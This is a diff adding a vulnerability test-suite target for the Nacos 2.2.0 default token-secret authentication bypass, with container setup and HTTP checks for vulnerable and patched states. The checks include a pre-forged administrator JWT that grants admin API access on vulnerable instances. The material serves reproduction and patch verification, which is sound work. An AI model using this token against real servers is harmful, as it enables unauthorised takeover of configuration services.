@@ -1,0 +1,110 @@
+apiVersion: vulnsuite/v1
+kind: Target
+
+metadata:
+  id: nacos-2.2.0-default-token-secret-auth-bypass
+  summary: "Nacos up to 2.2.0 ships a fixed, publicly known value for the key that signs its login tokens (nacos.core.auth.plugin.nacos.token.secret.key). On an instance with authentication enabled and that key left at its default, anyone can sign an accessToken for the nacos administrator offline and call every protected API without knowing a password."
+  vuln_refs: [VS-VULN-NACOS-DEFAULT-TOKEN-SECRET]
+  cwe: [CWE-798, CWE-321]
+  severity: critical
+  class: [vuln]
+  tags: [nacos, alibaba, java, auth-bypass, jwt, hardcoded-key, unauth]
+  references:
+    - https://github.com/alibaba/nacos/releases/tag/2.2.0.1
+    - https://github.com/alibaba/nacos/pull/9992
+    - https://github.com/alibaba/nacos/issues/10060
+    - https://nacos.io/en-us/docs/v2/guide/user/auth.html
+    - https://avd.aliyun.com/detail?id=AVD-2023-1655789
+    - https://cwe.mitre.org/data/definitions/321.html
+  maintainer: ruzfi
+  added: "2026-12-25"
+  disclosed: "2023-03-02"
+  fidelity: real
+  detection: custom-only
+  detected_by: ["nuclei:nacos-authentication-bypass"]
+  verified_on:
+    date: "2026-12-25"
+    vulnsuite: v0.9.4
+    host: linux/arm64
+    states: [vulnerable, patched]
+
+base:
+  kind: image
+  image: nacos/nacos-server:v2.2.0-slim
+  digest: sha256:e9a4a10384399fce92f47e9115f5f3ee6375fef899735747b24f72468984619c
+
+service:
+  ports:
+    - { container: 8848, protocol: http }
+  environment:
+    MODE: standalone
+    NACOS_AUTH_ENABLE: "true"
+    JVM_XMS: 256m
+    JVM_XMX: 512m
+    JVM_XMN: 128m
+  healthcheck:
+    http: { path: /nacos/v1/console/health/readiness, status: 200 }
+    timeout: 300s
+
+states:
+  vulnerable:
+    verify:
+      - http:
+          method: POST
+          path: "/nacos/v1/auth/login"
+          headers:
+            Content-Type: application/x-www-form-urlencoded
+          body: "username=nacos&password=nacos"
+          status: 200
+          body_matches: "\"accessToken\":\"[A-Za-z0-9_.-]+\""
+      - http:
+          method: GET
+          path: "/nacos/v1/auth/roles?pageNo=1&pageSize=9&search=accurate"
+          status: 403
+          body_matches: "\"message\":\"unknown user!\""
+          body_absent: "ROLE_ADMIN"
+      - http:
+          method: GET
+          path: "/nacos/v1/auth/roles?pageNo=1&pageSize=9&search=accurate&accessToken=eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiJuYWNvcyIsImV4cCI6NDEwMjQ0NDgwMH0.KNKg_g4T2muBwsSXqqSaMm0SdDotQBP4rG_bz1vhuHo"
+          status: 403
+          body_matches: "\"message\":\"token invalid!\""
+          body_absent: "ROLE_ADMIN"
+      - http:
+          method: GET
+          path: "/nacos/v1/auth/roles?pageNo=1&pageSize=9&search=accurate&accessToken=eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiJuYWNvcyIsImV4cCI6NDEwMjQ0NDgwMH0.Ne9QT0coKw7Buxszf22cTOD-AGvJ1fRhyZT2hYdEojY"
+          status: 200
+          body_matches: "\"pageItems\":\\[\\{\"role\":\"ROLE_ADMIN\",\"username\":\"nacos\"\\}\\]"
+  patched:
+    image: nacos/nacos-server:v2.2.1-slim
+    digest: sha256:b263d2efbc0bdb911cbc36875a82afeee93ac638964c7535cf5c2c956da45642
+    environment:
+      NACOS_AUTH_TOKEN: dnVsbnN1aXRlLXBhdGNoZWQtc3RhdGUtdG9rZW4tc2VjcmV0LWtleS1ub3QtdGhlLWRlZmF1bHQ=
+      NACOS_AUTH_IDENTITY_KEY: vulnsuite-identity
+      NACOS_AUTH_IDENTITY_VALUE: vulnsuite-identity-value
+    verify:
+      - http:
+          method: POST
+          path: "/nacos/v1/auth/login"
+          headers:
+            Content-Type: application/x-www-form-urlencoded
+          body: "username=nacos&password=nacos"
+          status: 200
+          body_matches: "\"accessToken\":\"[A-Za-z0-9_.-]+\""
+      - http:
+          method: GET
+          path: "/nacos/v1/auth/roles?pageNo=1&pageSize=9&search=accurate"
+          status: 403
+          body_matches: "\"message\":\"user not found!\""
+          body_absent: "ROLE_ADMIN"
+      - http:
+          method: GET
+          path: "/nacos/v1/auth/roles?pageNo=1&pageSize=9&search=accurate&accessToken=eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiJuYWNvcyIsImV4cCI6NDEwMjQ0NDgwMH0.KNKg_g4T2muBwsSXqqSaMm0SdDotQBP4rG_bz1vhuHo"
+          status: 403
+          body_matches: "\"message\":\"Invalid signature\""
+          body_absent: "ROLE_ADMIN"
+      - http:
+          method: GET
+          path: "/nacos/v1/auth/roles?pageNo=1&pageSize=9&search=accurate&accessToken=eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiJuYWNvcyIsImV4cCI6NDEwMjQ0NDgwMH0.Ne9QT0coKw7Buxszf22cTOD-AGvJ1fRhyZT2hYdEojY"
+          status: 403
+          body_matches: "\"message\":\"Invalid signature\""
+          body_absent: "ROLE_ADMIN"
